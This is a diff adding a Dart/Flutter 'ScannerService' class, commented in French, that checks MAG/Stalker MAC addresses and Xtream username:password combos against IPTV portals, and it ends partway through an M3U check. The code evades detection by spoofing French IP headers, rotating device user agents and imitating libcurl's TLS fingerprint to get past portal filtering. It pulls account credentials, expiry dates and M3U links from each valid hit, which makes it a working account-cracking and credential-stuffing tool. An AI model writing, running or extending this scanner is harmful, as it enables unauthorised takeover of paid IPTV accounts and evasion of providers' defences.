@@ -1,0 +1,792 @@
+import 'dart:convert';
+import 'dart:io';
+import 'dart:math';
+import 'package:dio/dio.dart';
+import 'package:dio/io.dart';
+import 'package:crypto/crypto.dart';
+import 'package:flutter_curl/flutter_curl.dart' hide Response;
+
+/// Scanner MAG/Stalker + Xtream + M3U.
+/// Méthode portée de Red_Bleu_PREMIUM_Duo_Scanner (Python) :
+/// chemin de portail intelligent, rotation IP française + User-Agent,
+/// retry/backoff sur codes transitoires, détection d'expiration
+/// multi-endpoints, validation du flux réel (create_link) pour le MAG,
+/// et test multi-modèles (MAG200, MAG250, MAG254, etc.) comme Proto Scanner.
+class ScannerService {
+  static const _magUserAgents = [
+    "Mozilla/5.0 (Linux; Android 10; U) AppleWebKit/537.36 (KHTML, like Gecko) MAG200 stbapp ver: 2 rev: 250 Safari/537.36",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) MAG250 stbapp ver: 2 rev: 250 Safari/537.36",
+    "Lavf/56.40.101",
+    "Lavf/62.4.100",
+    "VLC/3.0.21 LibVLC/3.0.21",
+    "OTT Navigator/1.7.1.6 (Linux;Android 12; tgoevv) VLC/3.0.18 Vetinari LibVLC/3.0.18",
+  ];
+
+  static const _xtreamUserAgents = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 11) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0 Mobile Safari/537.36",
+    "IPTVSmartersPlayer/3.1.5 (Linux;Android 9)",
+    "okhttp/4.9.3",
+    "VLC/3.0.18 LibVLC/3.0.18",
+  ];
+
+  static const _frenchIpRanges = [
+    [2, 8, 0, 0, 16], [2, 9, 0, 0, 17], [5, 48, 0, 0, 14], [31, 32, 0, 0, 13],
+    [37, 160, 0, 0, 12], [62, 34, 0, 0, 15], [78, 192, 0, 0, 11], [80, 214, 0, 0, 17],
+    [82, 64, 0, 0, 14], [83, 152, 0, 0, 13], [88, 120, 0, 0, 13], [89, 80, 0, 0, 12],
+    [90, 0, 0, 0, 9], [91, 160, 0, 0, 12], [94, 238, 0, 0, 15], [109, 0, 0, 0, 11],
+    [176, 128, 0, 0, 10], [193, 248, 0, 0, 14], [194, 158, 96, 0, 19], [213, 44, 0, 0, 16],
+  ];
+
+  static const _banCodes = {402, 403, 407, 429, 502, 503, 520};
+  static const _retryCodes = {429, 500, 502, 503, 504, 520, 521, 522, 523, 524};
+  static const _nullDates = {'', 'null', 'None', '0', 'false', '0000-00-00', '0000-00-00 00:00:00', '1970-01-01'};
+  static const _expKeys = [
+    'phone', 'exp_date', 'end_date', 'expires', 'expire', 'expiration',
+    'expiry', 'exp', 'tariff_expired_date', 'expiration_date',
+    'expire_date', 'validity', 'valid_till', 'end_time', 'subscription_end',
+  ];
+
+  int _slowCount = 0;
+  final _rnd = Random();
+
+  Dio _getDio(Map<String, String>? proxy) {
+    final dio = Dio(BaseOptions(
+      connectTimeout: const Duration(seconds: 10),
+      receiveTimeout: const Duration(seconds: 10),
+      responseType: ResponseType.plain,
+      validateStatus: (status) => status != null && status < 600,
+    ));
+
+    dio.httpClientAdapter = IOHttpClientAdapter(
+      createHttpClient: () {
+        final client = HttpClient();
+        client.badCertificateCallback = (cert, host, port) => true;
+        if (proxy != null && proxy.containsKey('http')) {
+          client.findProxy = (uri) => 'PROXY ${proxy['http']}';
+        }
+        return client;
+      },
+    );
+    return dio;
+  }
+
+  void _noteSlow(bool wasSlow) {
+    if (wasSlow) {
+      _slowCount = min(_slowCount + 1, 20);
+    } else {
+      _slowCount = max(_slowCount - 1, 0);
+    }
+  }
+
+  int _adaptiveTimeout(int base) {
+    if (_slowCount > 5) return max(base, 20);
+    if (_slowCount > 2) return max(base, 17);
+    return base;
+  }
+
+  String _randomUa(List<String> pool) => pool[_rnd.nextInt(pool.length)];
+
+  String _randomFrenchIp() {
+    final range = _frenchIpRanges[_rnd.nextInt(_frenchIpRanges.length)];
+    final bits = range[4];
+    final mask = bits == 0 ? 0 : (~((1 << (32 - bits)) - 1)) & 0xFFFFFFFF;
+    var start = (range[0] << 24) | (range[1] << 16) | (range[2] << 8) | range[3];
+    start = start & mask;
+    final end = start | (~mask & 0xFFFFFFFF);
+    final ipInt = start + _rnd.nextInt(max(1, end - start + 1));
+    return "${(ipInt >> 24) & 255}.${(ipInt >> 16) & 255}.${(ipInt >> 8) & 255}.${ipInt & 255}";
+  }
+
+  Future<bool> isServerReachable(String url) async {
+    try {
+      final dio = _getDio(null);
+      final response = await dio.get(url);
+      return response.statusCode != null && response.statusCode! > 0;
+    } catch (e) {
+      return false;
+    }
+  }
+
+  Map<String, String> _generateIds(String mac) {
+    final macClean = mac.toUpperCase().replaceAll('-', ':');
+    final sn = md5.convert(utf8.encode(macClean)).toString().toUpperCase();
+    final snCut = sn.substring(0, 13);
+    final device1 = sha256.convert(utf8.encode(macClean)).toString().toUpperCase();
+    final device2 = sha256.convert(utf8.encode(snCut)).toString().toUpperCase();
+    final signature = sha256.convert(utf8.encode('$snCut+$macClean')).toString().toUpperCase();
+    final adid = sha1.convert(utf8.encode(macClean)).toString().toUpperCase();
+
+    return {
+      'sn': sn, 'sn_cut': snCut, 'device1': device1, 'device2': device2,
+      'signature': signature, 'adid': adid,
+      'serial_cut': snCut, 'device_id': device1, 'device_id2': device2,
+    };
+  }
+
+  bool _isValidStalkerMac(String mac) {
+    if (mac.isEmpty) return false;
+    final m = mac.toUpperCase().replaceAll('-', ':');
+    const validPrefixes = ["00:1A:79:", "00:1B:79:", "00:1C:79:", "00:2A:79:"];
+    return validPrefixes.any((p) => m.startsWith(p));
+  }
+
+  Map<String, String> _getMagHeaders(String hostEndpoint, String serv, String ua, String macDecode, String adid, String ip, String token) {
+    final headers = {
+      "Referer": hostEndpoint,
+      "Host": serv,
+      "User-Agent": ua,
+      "Accept": "application/json,application/javascript,text/javascript,text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Accept-Encoding": "gzip, deflate, identity",
+      "Cookie": "mac=$macDecode; stb_lang=en; timezone=Europe/Paris; debug=1; adid=$adid",
+      "Cache-Control": "no-store, no-cache, must-revalidate",
+      "Pragma": "no-cache",
+      "X-User-Agent": "Model: MAG250; Link: Ethernet,WiFi",
+      "X-Forwarded-For": ip,
+      "X-Real-IP": ip,
+      "CF-Connecting-IP": ip,
+      "X-Originating-IP": ip,
+      "X-Forwarded-Host": hostEndpoint,
+      "X-Forwarded-Proto": "https",
+      "X-Requested-With": "XMLHttpRequest",
+      "X-proxy-cache": "MISS",
+      "Icy-MetaData": "1",
+      "Upgrade-Insecure-Requests": "1",
+      "DNT": "1"
+    };
+    if (token.isNotEmpty) headers["Authorization"] = "Bearer $token";
+    return headers;
+  }
+
+  /// GET avec retry/backoff sur les codes transitoires (429/5xx) et timeout adaptatif.
+  /// Utilise Dio pour les requêtes normales.
+  Future<Response?> _getWithRetry(Dio dio, String url, Map<String, String> headers, {int baseTimeout = 10, int maxTry = 3}) async {
+    for (var attempt = 0; attempt < maxTry; attempt++) {
+      final t = Duration(seconds: _adaptiveTimeout(baseTimeout));
+      dio.options.connectTimeout = t;
+      dio.options.receiveTimeout = t;
+      try {
+        final resp = await dio.get(url, options: Options(headers: headers, followRedirects: true));
+        if (resp.statusCode != null && _retryCodes.contains(resp.statusCode)) {
+          _noteSlow(true);
+          if (attempt < maxTry - 1) {
+            await Future.delayed(const Duration(milliseconds: 400));
+            continue;
+          }
+          return resp;
+        }
+        _noteSlow(false);
+        return resp;
+      } on DioException catch (e) {
+        final transient = e.type == DioExceptionType.connectionTimeout ||
+            e.type == DioExceptionType.receiveTimeout ||
+            e.type == DioExceptionType.connectionError;
+        _noteSlow(true);
+        if (transient && attempt < maxTry - 1) {
+          await Future.delayed(const Duration(milliseconds: 400));
+          continue;
+        }
+        return null;
+      } catch (_) {
+        return null;
+      }
+    }
+    return null;
+  }
+
+  // Client flutter_curl partagé (empreinte TLS libcurl = identique à Python/requests).
+  // Initialisé une seule fois ; gère les requêtes concurrentes du scan.
+  Client? _curlClient;
+  Future<Client>? _curlInit;
+
+  Future<Client> _getCurl() {
+    if (_curlClient != null) return Future.value(_curlClient!);
+    return _curlInit ??= () async {
+      final c = Client(verifySSL: false);
+      await c.init();
+      _curlClient = c;
+      return c;
+    }();
+  }
+
+  /// GET pour le Handshake MAG via flutter_curl (empreinte TLS libcurl).
+  /// C'est ce qui débloque les portails qui filtrent l'empreinte TLS de Dart.
+  Future<(String?, int?)> _getWithCurl(String url, Map<String, String> headers,
+      {int baseTimeout = 10, Map<String, String>? proxy}) async {
+    try {
+      final client = await _getCurl();
+      final t = Duration(seconds: _adaptiveTimeout(baseTimeout));
+
+      String? proxyStr;
+      final p = proxy?['http'];
+      if (p != null && p.isNotEmpty) {
+        proxyStr = p.startsWith('http') ? p : 'http://$p';
+      }
+
+      final res = await client.send(Request(
+        method: 'GET',
+        url: url,
+        headers: headers,
+        timeout: t,
+        connectTimeout: t,
+        proxy: proxyStr,
+      ));
+      _noteSlow(false);
+      return (res.text(), res.statusCode);
+    } catch (_) {
+      _noteSlow(true);
+      return (null, null);
+    }
+  }
+
+  Future<Map<String, dynamic>> checkAccount(String server, String combo, String type, Map<String, String>? proxy) async {
+    if (type == 'mag') {
+      return await _checkMac(server, combo, proxy);
+    }
+    final parts = combo.split(':');
+    if (parts.length < 2) return {'valid': false, 'responseCode': 'Format invalide'};
+    final user = parts[0];
+    final pass = parts.sublist(1).join(':');
+    if (type == 'm3u') {
+      return await _checkM3U(server, user, pass, proxy);
+    }
+    return await _checkXtream(server, user, pass, proxy);
+  }
+
+  Map<String, String> _normalizeMagPortal(String rawServer) {
+    var raw = rawServer.trim();
+    if (!raw.startsWith('http://') && !raw.startsWith('https://')) {
+      raw = 'http://$raw';
+    }
+    final parsed = Uri.parse(raw);
+    final scheme = parsed.scheme.isEmpty ? 'http' : parsed.scheme;
+    final isDefaultPort = (scheme == 'http' && parsed.port == 80) || (scheme == 'https' && parsed.port == 443);
+    final netloc = (parsed.hasPort && !isDefaultPort) ? '${parsed.host}:${parsed.port}' : parsed.host;
+    final portalBase = '$scheme://$netloc';
+
+    final path = parsed.path;
+    String hostEndpoint;
+    if (path.isEmpty || path == '/') {
+      hostEndpoint = '$portalBase/c/portal.php';
+    } else if (path.endsWith('.php')) {
+      hostEndpoint = '$portalBase$path';
+    } else {
+      hostEndpoint = '$portalBase${path.replaceAll(RegExp(r'/+$'), '')}/portal.php';
+    }
+
+    return {'hostEndpoint': hostEndpoint, 'portalBase': portalBase, 'serv': netloc};
+  }
+
+  List<dynamic> _parseGenreList(dynamic data) {
+    if (data is! Map) return [];
+    final js = data['js'] ?? data;
+    if (js is List) return js;
+    if (js is Map) {
+      for (final k in ['data', 'categories', 'results', 'items', 'list']) {
+        if (js[k] is List) return js[k];
+      }
+    }
+    return [];
+  }
+
+  List<String> _titlesFromList(List<dynamic> items) {
+    final out = <String>[];
+    for (final c in items) {
+      if (c is! Map) continue;
+      for (final f in ['title', 'category_name', 'name', 'genre_name', 'g_name']) {
+        final v = (c[f] ?? '').toString().trim();
+        if (v.isNotEmpty && v != 'null' && v != 'All' && v != '*') {
+          out.add(v);
+          break;
+        }
+      }
+    }
+    return out;
+  }
+
+  String? _extractExpiryFromJs(dynamic js) {
+    if (js is! Map) return null;
+    for (final k in _expKeys) {
+      final v = (js[k] ?? '').toString().trim();
+      if (v.isNotEmpty && !_nullDates.contains(v)) return v;
+    }
+    for (final sub in ['data', 'account', 'user', 'info']) {
+      final sd = js[sub];
+      if (sd is Map) {
+        for (final k in _expKeys) {
+          final v = (sd[k] ?? '').toString().trim();
+          if (v.isNotEmpty && !_nullDates.contains(v)) return v;
+        }
+      }
+    }
+    return null;
+  }
+
+  Future<String?> _deepExtractExpiration(Dio dio, String hostEndpoint, Map<String, String> headers, int timeoutSec) async {
+    final endpoints = [
+      '$hostEndpoint?type=account_info&action=get_main_info&JsHttpRequest=1-xml',
+      '$hostEndpoint?type=account_info&action=get_info&JsHttpRequest=1-xml',
+      '$hostEndpoint?type=account_info&action=get_account_info&JsHttpRequest=1-xml',
+      '$hostEndpoint?type=stb&action=get_profile&auth_second_step=1&hw_version_2=adece2bb1c34aa23affc14565c630e11f6e73ad1&JsHttpRequest=1-xml',
+      '$hostEndpoint?type=account_info&action=get_main_info&phone=&JsHttpRequest=1-xml',
+    ];
+    for (final ep in endpoints) {
+      try {
+        final r = await dio.get(ep, options: Options(headers: headers));
+        if (r.statusCode != 200) continue;
+        final text = r.data.toString();
+        try {
+          final data = r.data is Map ? r.data : jsonDecode(r.data);
+          final js = data is Map ? (data['js'] ?? data) : null;
+          final v = _extractExpiryFromJs(js);
+          if (v != null) return v;
+        } catch (_) {}
+        for (final k in _expKeys) {
+          final m = RegExp('"$k"\\s*:\\s*"?([^",}\\]]+)"?').firstMatch(text);
+          if (m != null) {
+            final v = m.group(1)!.trim();
+            if (v.isNotEmpty && !_nullDates.contains(v)) return v;
+          }
+        }
+      } catch (_) {
+        continue;
+      }
+    }
+    return null;
+  }
+
+  bool _isExpiryPast(String expires) {
+    final dt = _parseExpiryDate(expires);
+    if (dt == null) return false;
+    return dt.isBefore(DateTime.now());
+  }
+
+  DateTime? _parseExpiryDate(String raw) {
+    final s = raw.split('(').first.trim();
+    final ts = int.tryParse(s);
+    if (ts != null && ts > 1000000000) {
+      return DateTime.fromMillisecondsSinceEpoch(ts * 1000);
+    }
+    for (final fmt in [
+      RegExp(r'^(\d{4})-(\d{2})-(\d{2})'),
+      RegExp(r'^(\d{2})/(\d{2})/(\d{4})'),
+    ]) {
+      final m = fmt.firstMatch(s);
+      if (m != null) {
+        try {
+          if (fmt.pattern.startsWith(r'^(\d{4})')) {
+            return DateTime(int.parse(m.group(1)!), int.parse(m.group(2)!), int.parse(m.group(3)!));
+          } else {
+            return DateTime(int.parse(m.group(3)!), int.parse(m.group(2)!), int.parse(m.group(1)!));
+          }
+        } catch (_) {}
+      }
+    }
+    return null;
+  }
+
+  // --- MAG SCANNER : TEST DE MULTIPLES MÉTHODES (UA + Modèle MAG + Curl) ---
+  Future<Map<String, dynamic>> _checkMac(String server, String mac, Map<String, String>? proxy) async {
+    final dio = _getDio(proxy);
+    final macDecode = Uri.decodeComponent(mac).toUpperCase().replaceAll('-', ':');
+
+    if (!_isValidStalkerMac(macDecode)) {
+      return {'valid': false, 'reason': 'MAC non-Stalker', 'responseCode': 'FAIL'};
+    }
+
+    final ids = _generateIds(macDecode);
+    final portal = _normalizeMagPortal(server);
+    final hostEndpoint = portal['hostEndpoint']!;
+    final portalBase = portal['portalBase']!;
+    final serv = portal['serv']!;
+    final ip = _randomFrenchIp();
+
+    String? token;
+    String? successMethod;
+    String? successModel;
+
+    final methods = [
+      {'name': 'MAG200', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG200 stbapp ver: 2 rev: 250 Safari/533.3', 'model': 'MAG200'},
+      {'name': 'MAG250', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG250 stbapp ver: 4 rev: 1612 Mobile Safari/533.3', 'model': 'MAG250'},
+      {'name': 'MAG254', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG254 stbapp ver: 4 rev: 1412 Mobile Safari/533.3', 'model': 'MAG254'},
+      {'name': 'MAG270', 'ua': 'Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG270 stbapp ver: 2 rev: 250 Safari/533.3', 'model': 'MAG270'},
+      {'name': 'CF/Safari', 'ua': 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.1 Safari/605.1.15', 'model': 'MAG250'},
+      {'name': 'VLC', 'ua': 'VLC/3.0.21 LibVLC/3.0.21', 'model': 'MAG250'},
+    ];
+
+    for (final method in methods) {
+      final handshakeUrl = '$hostEndpoint?type=stb&action=handshake&token=&prehash=0&JsHttpRequest=1-xml';
+      final handshakeHeaders = _getMagHeaders(hostEndpoint, serv, method['ua']!, macDecode, ids['adid']!, ip, '');
+
+      try {
+        // 🚀 ON UTILISE FLUTTER CURL POUR LE HANDSHAKE (empreinte TLS Python)
+        final (body, statusCode) = await _getWithCurl(handshakeUrl, handshakeHeaders, proxy: proxy);
+
+        if (statusCode == 200 && body != null) {
+          try {
+            final data = jsonDecode(body);
+            token = data['js']?['token']?.toString();
+          } catch (_) {
+            final match = RegExp(r'"token"\s*:\s*"([^"]+)"').firstMatch(body);
+            if (match != null) token = match.group(1);
+          }
+
+          if (token != null && token != 'null' && token.isNotEmpty) {
+            successMethod = method['name'];
+            successModel = method['model'];
+            break;
+          }
+        }
+      } catch (_) {
+        continue;
+      }
+    }
+
+    if (token == null || token == 'null' || successMethod == null || successModel == null) {
+      return {'valid': false, 'reason': 'Aucune méthode n\'a fonctionné (No Token)', 'responseCode': '404 (No Token)'};
+    }
+
+    final stbHeaders = _getMagHeaders(hostEndpoint, serv, 
+        methods.firstWhere((m) => m['name'] == successMethod)['ua']!, 
+        macDecode, ids['adid']!, ip, token);
+
+    try {
+      final accountUrl = '$hostEndpoint?type=account_info&action=get_main_info&JsHttpRequest=1-xml';
+      final respAccount = await _getWithRetry(dio, accountUrl, stbHeaders);
+
+      if (respAccount == null) {
+        return {'valid': false, 'reason': 'Erreur réseau', 'responseCode': 'ERROR'};
+      }
+      if (_banCodes.contains(respAccount.statusCode) || respAccount.data.toString().contains('Blocked')) {
+        return {'valid': false, 'responseCode': 'BAN', 'reason': 'IP Blocked'};
+      }
+
+      dynamic accountJs;
+      try {
+        final data = respAccount.data is Map ? respAccount.data : jsonDecode(respAccount.data);
+        accountJs = data is Map ? (data['js'] ?? data) : null;
+      } catch (_) {}
+
+      if (accountJs is! Map) {
+        return {'valid': false, 'reason': 'No account info', 'responseCode': '${respAccount.statusCode} (No Account)'};
+      }
+
+      String expires = _extractExpiryFromJs(accountJs) ?? 'Inconnu';
+      if (expires == 'Inconnu') {
+        expires = await _deepExtractExpiration(dio, hostEndpoint, stbHeaders, _adaptiveTimeout(10)) ?? 'Inconnu';
+      }
+
+      if (expires != 'Inconnu' && _isExpiryPast(expires)) {
+        return {'valid': false, 'reason': 'MAC expirée', 'responseCode': 'EXPIRED'};
+      }
+
+      int liveCount = 0;
+      List<String> liveCats = [];
+      String genreId = '3';
+      for (final ep in [
+        '$hostEndpoint?type=itv&action=get_genres&JsHttpRequest=1-xml',
+        '$hostEndpoint?type=itv&action=get_all_channels&JsHttpRequest=1-xml',
+        '$hostEndpoint?action=get_categories&type=itv&JsHttpRequest=1-xml',
+        '$hostEndpoint?type=itv&action=get_categories&JsHttpRequest=1-xml',
+      ]) {
+        try {
+          final r = await dio.get(ep, options: Options(headers: stbHeaders));
+          if (r.statusCode != 200) continue;
+          final data = r.data is Map ? r.data : jsonDecode(r.data);
+          final list = _parseGenreList(data).where((g) => g is Map && g['id'].toString() != '*' && g['id'].toString().isNotEmpty).toList();
+          if (list.isEmpty) continue;
+          liveCount = list.length;
+          genreId = list.first['id'].toString();
+          liveCats = _titlesFromList(list);
+          break;
+        } catch (_) {
+          continue;
+        }
+      }
+
+      Future<(int, List<String>)> fetchCategories(String urlType) async {
+        for (final ep in [
+          '$hostEndpoint?type=$urlType&action=get_categories&JsHttpRequest=1-xml',
+          '$hostEndpoint?action=get_categories&type=$urlType&JsHttpRequest=1-xml',
+        ]) {
+          try {
+            final r = await dio.get(ep, options: Options(headers: stbHeaders));
+            if (r.statusCode != 200) continue;
+            final data = r.data is Map ? r.data : jsonDecode(r.data);
+            final list = _parseGenreList(data).where((c) => c is Map && c['id'].toString() != '*' && c['id'].toString().isNotEmpty).toList();
+            if (list.isEmpty) continue;
+            return (list.length, _titlesFromList(list));
+          } catch (_) {
+            continue;
+          }
+        }
+        return (0, <String>[]);
+      }
+
+      final (vodCount, vodCats) = await fetchCategories('vod');
+      final (seriesCount, seriesCats) = await fetchCategories('series');
+
+      if (liveCount == 0 && vodCount == 0 && seriesCount == 0) {
+        return {'valid': false, 'reason': 'Compte vide', 'responseCode': 'FAIL'};
+      }
+
+      String? idChaine;
+      String? realCmd;
+      try {
+        final channelsUrl = '$hostEndpoint?type=itv&action=get_ordered_list&genre=$genreId&force_ch_link_check=&fav=0&sortby=number&hd=0&p=1&JsHttpRequest=1-xml';
+        final chResp = await dio.get(channelsUrl, options: Options(headers: stbHeaders));
+        final chText = chResp.data.toString();
+        if (!chText.contains('localhost') && !chText.contains('AD_Puree') && chText.contains('"cmd":"')) {
+          final m = RegExp(r'"cmd"\s*:\s*"([^"]+)"').firstMatch(chText);
+          if (m != null) realCmd = m.group(1)!.replaceAll(r'\/', '/');
+        } else {
+          try {
+            final chData = chResp.data is Map ? chResp.data : jsonDecode(chResp.data);
+            final jsNode = chData is Map ? chData['js'] : null;
+            if (jsNode is Map && jsNode['data'] is List && (jsNode['data'] as List).isNotEmpty) {
+              idChaine = jsNode['data'][0]['id'].toString();
+            } else if (jsNode is List && jsNode.isNotEmpty) {
+              idChaine = jsNode[0]['id'].toString();
+            }
+          } catch (_) {
+            final m2 = RegExp(r'"id"\s*:\s*"?(\d+)"?').firstMatch(chText);
+            if (m2 != null) idChaine = m2.group(1);
+          }
+        }
+      } catch (_) {}
+
+      if (realCmd == null && idChaine != null) {
+        try {
+          final createLinkUrl = '$hostEndpoint?type=itv&action=create_link&cmd=ffmpeg%20http://localhost/ch/${idChaine}_&series=&forced_storage=0&disable_ad=0&download=0&force_ch_link_check=0&JsHttpRequest=1-xml';
+          final linkResp = await dio.get(createLinkUrl, options: Options(headers: stbHeaders));
+          final linkText = linkResp.data.toString();
+          try {
+            final linkData = linkResp.data is Map ? linkResp.data : jsonDecode(linkResp.data);
+            final js = linkData is Map ? linkData['js'] : null;
+            realCmd = (js is Map ? js['cmd']?.toString() : null) ?? '';
+          } catch (_) {}
+          if (realCmd == null || realCmd.isEmpty) {
+            final m3 = RegExp(r'"cmd"\s*:\s*"([^"]+)"').firstMatch(linkText);
+            if (m3 != null) realCmd = m3.group(1)!.replaceAll(r'\/', '/');
+          }
+        } catch (_) {}
+      }
+
+      final fluxUrl = (realCmd ?? '').replaceAll('ffmpeg ', '').replaceAll('ffmpeg', '').trim();
+      String fluxStatus = 'N/A';
+      if (fluxUrl.isNotEmpty) {
+        try {
+          final fluxResp = await dio.get(fluxUrl, options: Options(headers: stbHeaders, followRedirects: false));
+          fluxStatus = '${fluxResp.statusCode}';
+        } catch (_) {
+          fluxStatus = 'ERR';
+        }
+      }
+
+      String? userVal;
+      String? passVal;
+      try {
+        for (final uk in ['login', 'username', 'user', 'name']) {
+          final v = (accountJs[uk] ?? '').toString().trim();
+          if (v.isNotEmpty && v != 'null' && v != '0') { userVal = v; break; }
+        }
+        for (final pk in ['password', 'pass', 'passwd', 'pwd']) {
+          final v = (accountJs[pk] ?? '').toString().trim();
+          if (v.isNotEmpty && v != 'null' && v != '0') { passVal = v; break; }
+        }
+      } catch (_) {}
+
+      String realUrl = '';
+      if (fluxUrl.isNotEmpty) {
+        try {
+          final fu = Uri.parse(fluxUrl);
+          if (fu.scheme.isNotEmpty && fu.host.isNotEmpty) {
+            realUrl = fu.hasPort ? '${fu.scheme}://${fu.host}:${fu.port}' : '${fu.scheme}://${fu.host}';
+          }
+        } catch (_) {}
+      }
+
+      String m3uVal = 'No M3U';
+      if (userVal != null && passVal != null) {
+        final base = realUrl.isNotEmpty ? realUrl : portalBase;
+        m3uVal = '$base/get.php?username=$userVal&password=$passVal&type=m3u';
+      }
+
+      return {
+        'valid': true, 'type': 'mag', 'mac': macDecode, 'host': hostEndpoint,
+        'exp': expires, 'live': liveCount, 'vod': vodCount, 'series': seriesCount,
+        'live_cats': liveCats, 'vod_cats': vodCats, 'series_cats': seriesCats,
+        'device_ids': ids, 'responseCode': '200', 'method_used': successMethod,
+        'model_used': successModel, 'flux_status': fluxStatus, 'user': userVal, 'pass': passVal, 'm3u': m3uVal,
+      };
+    } catch (e) {
+      return {'valid': false, 'reason': 'Erreur', 'responseCode': 'ERROR'};
+    }
+  }
+
+  (String, String) _parseXtreamExpiry(dynamic expVal) {
+    final raw = (expVal ?? '').toString().trim();
+    if (raw.isEmpty || _nullDates.contains(raw)) return ('Unlimited', '9999');
+    final ts = int.tryParse(raw);
+    if (ts != null && ts > 1000000000) {
+      final dt = DateTime.fromMillisecondsSinceEpoch(ts * 1000);
+      final days = dt.difference(DateTime.now()).inDays;
+      return ('${dt.day}/${dt.month}/${dt.year}', '$days');
+    }
+    final dt = _parseExpiryDate(raw);
+    if (dt != null) {
+      final days = dt.difference(DateTime.now()).inDays;
+      return ('${dt.day}/${dt.month}/${dt.year}', '$days');
+    }
+    return (raw, '?');
+  }
+
+  Future<Response?> _tryXtreamEndpoints(Dio dio, String base, String user, String pass, Map<String, String> headers, int timeoutSec) async {
+    final u = Uri.encodeComponent(user);
+    final p = Uri.encodeComponent(pass);
+    for (final ep in ['$base/player_api.php?username=$u&password=$p', '$base/panel_api.php?username=$u&password=$p', '$base/api/player_api.php?username=$u&password=$p']) {
+      final r = await _getWithRetry(dio, ep, headers, baseTimeout: timeoutSec);
+      if (r != null && r.statusCode == 200) {
+        final text = r.data.toString().trim();
+        if (text.startsWith('{') || text.startsWith('[')) {
+          try {
+            final data = r.data is Map ? r.data : jsonDecode(r.data);
+            if (data is Map && (data.containsKey('user_info') || data.containsKey('server_info'))) {
+              return r;
+            }
+          } catch (_) {}
+        }
+      }
+    }
+    return null;
+  }
+
+  Future<Map<String, dynamic>> _checkXtream(String server, String user, String pass, Map<String, String>? proxy) async {
+    final dio = _getDio(proxy);
+    var base = server.trimRight().replaceAll(RegExp(r'/+$'), '');
+    if (base.endsWith('/c')) {
+      base = base.substring(0, base.length - 2);
+    }
+    if (!base.startsWith('http')) base = 'http://$base';
+
+    final ua = _randomUa(_xtreamUserAgents);
+    final headers = {'User-Agent': ua, 'Accept': '*/*', 'Connection': 'keep-alive'};
+
+    final resp = await _tryXtreamEndpoints(dio, base, user, pass, headers, 12);
+    if (resp == null) {
+      return {'valid': false, 'responseCode': 'FAIL'};
+    }
+
+    dynamic data;
+    try {
+      data = resp.data is Map ? resp.data : jsonDecode(resp.data);
+    } catch (_) {
+      return {'valid': false, 'reason': 'Reponse non-JSON', 'responseCode': 'FAIL'};
+    }
+
+    if (data is! Map) {
+      return {'valid': false, 'reason': 'user_info vide', 'responseCode': 'FAIL'};
+    }
+    var ui = data['user_info'];
+    if (ui == null) {
+      if (data.containsKey('auth') || data.containsKey('username') || data.containsKey('status')) {
+        ui = data;
+      } else {
+        return {'valid': false, 'reason': 'user_info vide', 'responseCode': 'FAIL'};
+      }
+    }
+
+    if ('${ui['auth']}' == '0' || ui['status'] == 'Disabled' || ui['status'] == 'Banned' || '${ui['status']}'.toLowerCase() == 'banned' || '${ui['status']}'.toLowerCase() == 'disabled') {
+      return {'valid': false, 'reason': 'Compte banni/désactivé', 'responseCode': 'FAIL'};
+    }
+
+    final (expires, days) = _parseXtreamExpiry(ui['exp_date']);
+    if (days != '9999' && days != '?') {
+      final d = int.tryParse(days);
+      if (d != null && d < 0) {
+        return {'valid': false, 'reason': 'expire', 'responseCode': 'FAIL'};
+      }
+    }
+
+    int live = 0, vod = 0, series = 0;
+    List<String> liveNames = [], vodNames = [], seriesNames = [];
+
+    final endpoints = [
+      {'act': 'get_live_categories', 'key': 'live'},
+      {'act': 'get_vod_categories', 'key': 'vod'},
+      {'act': 'get_series_categories', 'key': 'series'},
+    ];
+
+    for (final ep in endpoints) {
+      final u = Uri.encodeComponent(user);
+      final p = Uri.encodeComponent(pass);
+      for (final url in [
+        '$base/player_api.php?username=$u&password=$p&action=${ep['act']}',
+        '$base/panel_api.php?username=$u&password=$p&action=${ep['act']}',
+      ]) {
+        try {
+          final respCat = await dio.get(url, options: Options(headers: headers));
+          if (respCat.statusCode == 200) {
+            final cats = respCat.data is List ? respCat.data : jsonDecode(respCat.data);
+            if (cats is List && cats.isNotEmpty) {
+              final names = cats.where((c) => c is Map && c['category_name'] != null).map((c) => c['category_name'].toString()).toList();
+              if (ep['key'] == 'live') { live = cats.length; liveNames = names; }
+              if (ep['key'] == 'vod') { vod = cats.length; vodNames = names; }
+              if (ep['key'] == 'series') { series = cats.length; seriesNames = names; }
+              break;
+            }
+          }
+        } catch (_) {
+          continue;
+        }
+      }
+    }
+
+    String hitType = 'EMPTY';
+    if ('${ui['is_trial']}' == '1') {
+      hitType = 'TRIAL';
+    } else if (live > 0 && vod > 0 && series > 0) {
+      hitType = 'FULL';
+    } else if (live > 0) {
+      hitType = 'LIVE';
+    } else if (vod > 0) {
+      hitType = 'VOD';
+    } else if (series > 0) {
+      hitType = 'SERIES';
+    }
+
+    if (hitType == 'EMPTY') {
+      return {'valid': false, 'reason': 'Compte vide', 'responseCode': 'FAIL'};
+    }
+
+    return {
+      'valid': true, 'type': 'xtream', 'user': user, 'pass': pass, 'host': base,
+      'exp': expires, 'days': days, 'live': live, 'vod': vod, 'series': series,
+      'live_cats': liveNames, 'vod_cats': vodNames, 'series_cats': seriesNames,
+      'hit_type': hitType, 'max_conn': ui['max_connections'] ?? '1', 'responseCode': '200',
+      'm3u': '$base/get.php?username=$user&password=$pass&type=m3u_plus',
+    };
+  }
+
+  Future<Map<String, dynamic>> _checkM3U(String server, String user, String pass, Map<String, String>? proxy) async {
